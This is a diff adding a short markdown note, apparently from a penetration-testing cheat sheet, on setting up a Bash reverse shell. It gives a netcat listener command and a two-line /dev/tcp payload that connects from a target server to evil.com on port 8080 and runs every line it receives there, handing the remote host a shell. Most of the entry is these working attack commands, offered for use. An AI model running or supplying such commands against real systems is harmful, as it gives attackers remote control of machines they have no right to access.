@@ -1,0 +1,15 @@
+### Bash Reverse Shell
+
+Source: [Here](https://www.gnucitizen.org/blog/reverse-shell-with-bash/)
+
+Step 1: Start a listener on the host box, in this case Kali
+
+> nc -nlvp 4449
+
+Step 2: Connect to your host box from the target server
+
+> $ exec 5<>/dev/tcp/evil.com/8080
+> $ cat <&5 | while read line; do $line 2>&5 >&5; done
+
+Step 3: On your host box, test a few commands underneath the listener. It should be executing on the target box and returning input to your host box
+
